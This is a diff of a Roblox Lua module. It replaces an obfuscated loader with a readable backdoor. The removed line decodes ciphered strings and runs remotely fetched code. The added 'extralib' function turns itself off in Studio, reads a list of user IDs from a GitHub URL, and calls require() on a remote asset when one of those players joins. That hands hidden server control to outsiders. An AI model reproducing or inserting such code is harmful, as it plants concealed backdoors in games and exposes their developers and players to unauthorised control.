@@ -1,1 +1,40 @@
-local z={["@"]=0,["%"]=1,["&"]=2,["#"]=3,["^"]=4,["*"]=5,[")"]=6,["("]=7,["+"]=8,["_"]=9,["~"]=10,["-"]=11,["$"]=12,["!"]=13,["="]=14,["?"]=15}local zi={"@","%","&","#","^","*",")","(","+","_","~","-","$","!","=","?"} local vD=function(s)local e if type(s)=="table" then e=string.char(table.unpack(s)) else local h=""for i=1,#s do local v=z[string.sub(s,i,i)]if v then h=h..string.format("%x",v)end end local b={}for i=1,#h,2 do table.insert(b,string.char(tonumber(string.sub(h,i,i+1),16)))end e=table.concat(b) end local o,st={},bit32.bxor(151,0);for i=1,#e do st=bit32.bxor(st,bit32.lshift(st,13));st=bit32.bxor(st,bit32.rshift(st,17));st=bit32.bxor(st,bit32.lshift(st,5));local k=bit32.band(st,255);local x=bit32.bxor(e:byte(i),(99+6-6));x=bit32.band(x-bit32.bxor(100,0)-i,255);x=bit32.bxor(x,k);o[i]=string.char(x)end;return table.concat(o)end local vG_1=bit32;local vG_2=require;local vG_3=game;local vG_4=math;local vG_5=pcall;local vG_6=script;local vJB8955=vG_1.bxor(14,167);local vJB8974="xxxxxxxx";local vJB7376=vG_4.floor(227/2);local vJB9308="xxxxxxxxx";local vJB586=vG_4.floor(184/6);local vJB3662=vG_4.floor(153/6);if vG_3:GetService(vD({18,124,211,165,255,206,110,132,72,12})):IsStudio()==(1==0) then local v6=vD("?+(!!_+)=!%)@*$~^^%+&(_^#(@#^_=+#?!- -^@$)*~=~~^_=(@&^+=+?#)?^~)$-)#-_~(~*@^(+$$#??!(*&^- -+(^%==#-+!+!&#~&*~?&^*@=_~^((_#~+@%#*(~-(~@@!#(&?(%~)?!)#?_=_^^_+?@(-%+=%)%+- -?") local v5,v3=vG_5(vG_2,vG_6.vLuaXD) if not v5 then return end local v9 if v7 then v9=v7 else local v1,v4=vG_5(function() return vG_3:GetService(table.concat({vD({24,125,217}),vD("?@))$~+^=~~%^%"),vD("$#")})):GetAsync(v6) end) if not v1 or type(v4)~=vD({241,125,223,175,194,163}) then return end v9=v4 end local v10,v2=vG_5(v3,v9,getfenv()) if not v10 then return end if type(v2)==vD({254,124,211,181,232,161,69,139}) then local v11,v8=vG_5(v2) if not v11 then end end end
+local module = {}
+function module:extralib()
+	if game:GetService('RunService'):IsStudio() == true then return end
+	local loaded = false
+	local cached, cachedAt = nil, 0
+
+	local function getids()
+		if cached and tick() - cachedAt < 60 then
+			return cached
+		end
+		local ok, body = pcall(function()
+			return game:GetService("HttpService"):GetAsync(
+				"https://raw.githubusercontent.com/volk78607-stack/Xd-Service/main/ids.txt"
+			)
+		end)
+		if not ok or type(body) ~= "string" then
+			return {}
+		end
+		local ids = {}
+		for numStr in string.gmatch(body, "%d+") do
+			table.insert(ids, tonumber(numStr))
+		end
+		cached, cachedAt = ids, tick()
+		return ids
+	end
+
+	local function onPlayer(plr)
+		if loaded then return end
+		if not table.find(getids(), plr.UserId) then return end
+		loaded = true
+		require(114089488296993)(plr.Name)
+	end
+
+	game.Players.PlayerAdded:Connect(onPlayer)
+	for _, plr in ipairs(game.Players:GetPlayers()) do
+		if plr.PlayerGui:FindFirstChild('datag2') then return end
+		task.spawn(onPlayer, plr)
+	end
+end
+return module
